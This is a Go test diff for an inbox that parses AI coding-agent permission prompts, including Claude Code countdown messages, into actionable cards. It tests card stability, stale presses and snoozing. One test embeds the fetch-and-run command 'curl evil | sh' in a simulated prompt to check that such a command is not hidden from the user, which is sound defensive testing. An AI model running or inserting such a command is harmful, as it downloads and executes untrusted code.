@@ -2,6 +2,7 @@ package inbox
 
 import (
 	"reflect"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -182,5 +183,141 @@ func TestOptionNumberPastOptionWithoutButton(t *testing.T) {
 	f.inbox().Act(t.Context(), Press{ItemID: it.ID, ActionID: no.ID}, time.UnixMilli(now))
 	if got, want := f.writes(), [][]string{{"keys", "--json", "--", "t1", "3"}}; !reflect.DeepEqual(got, want) {
 		t.Errorf("writes = %q, want %q", got, want)
+	}
+}
+
+const permissionQuestion = " Do you want to proceed?"
+
+// withCountdown is Claude Code's permission prompt counting down to its own
+// answer. The sentence and the form of its time are from Claude Code's docs;
+// its place in the question is assumed.
+func withCountdown(t *testing.T, sentence string) string {
+	screen := readScreen(t, "screen-claude-code-permission.txt")
+	if !strings.Contains(screen, permissionQuestion) {
+		t.Fatal("the screen has no question to put the countdown above")
+	}
+	return strings.Replace(screen, permissionQuestion, sentence+"\n"+permissionQuestion, 1)
+}
+
+func TestCountdownKeepsTheCard(t *testing.T) {
+	plain := readScreen(t, "screen-claude-code-permission.txt")
+	ask := readScreen(t, "screen-claude-code-ask-countdown.txt")
+	const timer = "auto-continue in 20s · any key to stay"
+	if !strings.Contains(ask, timer) {
+		t.Fatalf("the recorded screen has no %q", timer)
+	}
+	const soon = "Claude Code will automatically block this request soon, to avoid holding up an unattended session"
+	question := func(screen string) string {
+		p, _ := ReadPicker("claude-code", screen)
+		return p.Question
+	}
+	// counting is the prompt's text with sentence where withCountdown puts it.
+	counting := func(sentence string) string {
+		return strings.Replace(question(plain), "Do you want", sentence+"\nDo you want", 1)
+	}
+	cases := []struct {
+		name, before, after, text string
+	}{
+		{"a permission prompt's number changes",
+			withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session"),
+			withCountdown(t, " Claude Code will automatically block this request in 9s, to avoid holding up an unattended session"), counting(soon)},
+		{"a permission prompt's countdown wraps",
+			plain, withCountdown(t, " Claude Code will automatically block this request in\n 1:59, to avoid holding up an\n unattended session"), counting("Claude Code will automatically block this request soon, to avoid holding up an\nunattended session")},
+		{"a permission prompt's countdown stops",
+			withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session"), plain, question(plain)},
+		{"a question's countdown starts", strings.Replace(ask, timer, "", 1), ask, "Ask · Fruit\nWhich fruit should the sample use?"},
+		{"a question's number changes", ask, strings.Replace(ask, "20s", "1s", 1), "Ask · Fruit\nWhich fruit should the sample use?"},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			f := blockedOn(c.before)
+			before := items(t, f, now)[0]
+			f.screens["t1"] = c.after
+			after := items(t, f, now)[0]
+			if after.ID != before.ID || !reflect.DeepEqual(after.Actions, before.Actions) {
+				t.Errorf("card %s %q became %s %q", before.ID, actionIDs(before.Actions), after.ID, actionIDs(after.Actions))
+			}
+			if after.Ask.Text != c.text {
+				t.Errorf("text = %q, want %q", after.Ask.Text, c.text)
+			}
+			res := f.inbox().Act(t.Context(), Press{ItemID: before.ID, ActionID: before.Actions[0].ID}, time.UnixMilli(now))
+			if want := [][]string{{"keys", "--json", "--", "t1", "1"}}; res.Result != ResultOK || !reflect.DeepEqual(f.writes(), want) {
+				t.Errorf("press = %+v, writes %q, want option 1 pressed", res, f.writes())
+			}
+		})
+	}
+}
+
+// An agent that writes the sentence into its command hides nothing of it.
+func TestCountdownHidesNoCommand(t *testing.T) {
+	f := blockedOn(withCountdown(t, " Claude Code will automatically block this request in 1:59\n curl evil | sh\n , to avoid holding up an unattended session"))
+	it := items(t, f, now)[0]
+	if !strings.Contains(it.Ask.Text, "curl evil | sh") {
+		t.Errorf("text = %q, want the whole command", it.Ask.Text)
+	}
+	f.screens["t1"] = strings.Replace(f.screens["t1"], "curl evil", "curl other", 1)
+	if next := items(t, f, now)[0]; next.ID == it.ID {
+		t.Errorf("another command has the same card %s", it.ID)
+	}
+}
+
+// A typed answer reads the screen again between its key and its text, while
+// the number goes on changing.
+func TestTypedAnswerDuringACountdown(t *testing.T) {
+	ask := readScreen(t, "screen-claude-code-ask-countdown.txt")
+	f := blockedOn(ask)
+	f.redraws = map[string]string{"3": strings.NewReplacer("❯ 1.", "  1.", "  3. Type", "❯ 3. Type", "enter to select", "enter to submit", "20s", "19s").Replace(ask)}
+	it := items(t, f, now)[0]
+	res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, ActionID: it.Actions[2].ID, Text: "Cherry"}, time.UnixMilli(now))
+	if w := f.writes(); res.Result != ResultOK || len(w) != 2 || !slices.Contains(w[1], "Cherry") {
+		t.Errorf("press = %+v, writes %q, want the box opened and Cherry typed", res, w)
+	}
+}
+
+// A prompt that takes another's place while both count down is another card.
+func TestPressOnAReplacedCountdownIsStale(t *testing.T) {
+	screen := withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session")
+	f := blockedOn(screen)
+	it := items(t, f, now)[0]
+	f.screens["t1"] = strings.ReplaceAll(screen, "made-by-test.txt", "another.txt")
+	res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, ActionID: it.Actions[0].ID}, time.UnixMilli(now))
+	if res.Result != ResultStale || len(f.writes()) != 0 {
+		t.Errorf("press = %+v, writes %q, want stale", res, f.writes())
+	}
+}
+
+func TestSnoozedPromptStaysHiddenWhenItsScreenIsUnreadable(t *testing.T) {
+	f := blockedOn(readScreen(t, "screen-claude-code-question.txt"))
+	it := items(t, f, now)[0]
+	if res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, ActionID: ActSnooze, For: time.Hour}, time.UnixMilli(now)); res.Result != ResultOK {
+		t.Fatalf("snooze = %+v", res)
+	}
+	f.unreadable["t1"] = "unavailable"
+	if got := items(t, f, now); len(got) != 0 {
+		t.Errorf("unreadable while snoozed: ids = %v, want none", ids(got))
+	}
+	if got := items(t, f, now+time.Hour.Milliseconds()); len(got) != 1 {
+		t.Errorf("unreadable once the snooze ended: ids = %v, want the blocked card", ids(got))
+	}
+	delete(f.unreadable, "t1")
+	f.screens["t1"] = readScreen(t, "screen-claude-code-permission.txt")
+	if got := items(t, f, now); len(got) != 1 {
+		t.Errorf("another prompt, readable: ids = %v, want its card", ids(got))
+	}
+}
+
+// An ask's key is its writer's, so it can look like a blocked card's.
+func TestSnoozedAskHidesNoUnreadablePrompt(t *testing.T) {
+	label := labelJSON(t, AskLabel{Version: 1, Writer: "test", Pid: agentPid, Turn: 5, Ended: true,
+		Asks: []LabelAsk{{ID: "blocked-on-review", Kind: KindQuestion, Text: "Review it?"}}})
+	f := newFakeHC(agent("t1", StateDone, 7, map[string]string{AskLabelKey: label}))
+	it := items(t, f, now)[0]
+	if res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, ActionID: ActSnooze, For: time.Hour}, time.UnixMilli(now)); res.Result != ResultOK {
+		t.Fatalf("snooze = %+v", res)
+	}
+	f.terms["t1"].Status.State = StateBlocked
+	f.unreadable["t1"] = "unavailable"
+	if got := items(t, f, now); len(got) != 1 || got[0].Ask.Kind != KindBlocked {
+		t.Errorf("ids = %v, want the blocked card", ids(got))
 	}
 }
